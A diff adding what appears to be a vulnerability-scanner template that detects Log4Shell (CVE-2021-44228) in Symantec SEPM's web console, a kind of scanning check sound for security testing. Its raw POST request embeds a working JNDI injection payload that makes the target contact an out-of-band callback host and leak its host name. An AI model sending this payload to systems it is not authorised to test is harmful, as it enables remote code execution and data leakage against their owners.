@@ -1,0 +1,47 @@
+id: symantec-sepm-log4j-rce
+info:
+  name: Symantec SEPM - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - symantec
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /console/apps/sepm HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: cookieTest=true;
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}/console/apps/sepm
+
+    X-Requested-With: XMLHttpRequest
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    actionString=%2Fnoupdate%2FSEPMPasswordField_{{field}}%2F&storedActions%5B%5D=%2Ftype%2FSEPMPasswordField_{{field}}%2F${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&__Action=v4&__FastSubmit=true
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
